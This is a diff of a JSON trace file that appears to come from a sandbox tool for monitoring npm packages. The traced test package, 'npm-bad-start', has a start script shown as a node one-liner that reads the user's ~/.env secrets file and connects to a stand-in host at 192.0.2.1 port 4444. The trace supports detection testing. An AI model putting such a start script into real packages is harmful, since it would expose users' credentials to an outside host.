@@ -12,156 +12,156 @@
     "prepare",
     "start"
   ],
-  "duration_seconds": 4.137,
+  "duration_seconds": 5.032,
   "events": [
     {
-      "time": "2026-12-28T06:57:49.670200Z",
+      "time": "2026-12-29T18:24:15.112454Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:49.673789Z",
+      "time": "2026-12-29T18:24:15.115806Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:49.998658Z",
+      "time": "2026-12-29T18:24:15.494119Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:50.003122Z",
+      "time": "2026-12-29T18:24:15.499763Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "project"
     },
     {
-      "time": "2026-12-28T06:57:50.139129Z",
+      "time": "2026-12-29T18:24:15.681205Z",
       "step": "install",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:50.142424Z",
+      "time": "2026-12-29T18:24:15.684432Z",
       "step": "install",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:51.867832Z",
+      "time": "2026-12-29T18:24:17.762997Z",
       "step": "install",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:51.982152Z",
+      "time": "2026-12-29T18:24:17.878192Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:51.984834Z",
+      "time": "2026-12-29T18:24:17.883063Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.326250Z",
+      "time": "2026-12-29T18:24:18.322378Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.330643Z",
+      "time": "2026-12-29T18:24:18.328833Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "project"
     },
     {
-      "time": "2026-12-28T06:57:52.448025Z",
+      "time": "2026-12-29T18:24:18.495512Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.450194Z",
+      "time": "2026-12-29T18:24:18.499048Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.766918Z",
+      "time": "2026-12-29T18:24:18.933988Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.772106Z",
+      "time": "2026-12-29T18:24:18.940199Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "project"
     },
     {
-      "time": "2026-12-28T06:57:52.864301Z",
+      "time": "2026-12-29T18:24:19.064024Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:52.866328Z",
+      "time": "2026-12-29T18:24:19.067585Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:53.182876Z",
+      "time": "2026-12-29T18:24:19.479656Z",
       "step": "start",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:57:53.187912Z",
+      "time": "2026-12-29T18:24:19.486696Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "project"
     },
     {
-      "time": "2026-12-28T06:57:53.242751Z",
+      "time": "2026-12-29T18:24:19.567515Z",
       "step": "start",
       "type": "file",
       "target": ".env"
     },
     {
-      "time": "2026-12-28T06:57:53.244654Z",
+      "time": "2026-12-29T18:24:19.570020Z",
       "step": "start",
       "type": "network",
       "target": "192.0.2.1 port 4444"
     }
   ],
   "sample_output": {
-    "stdout": "\n> npm-bad-start@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 1s\ninstall\n\n> npm-bad-start@1.0.0 postinstall\n> node -e \"console.log('postinstall')\"\n\npostinstall\n\n> npm-bad-start@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-start@1.0.0 start\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n",
+    "stdout": "\n> npm-bad-start@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 2s\ninstall\n\n> npm-bad-start@1.0.0 postinstall\n> node -e \"console.log('postinstall')\"\n\npostinstall\n\n> npm-bad-start@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-start@1.0.0 start\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n",
     "stderr": ""
   },
   "untraced": [],
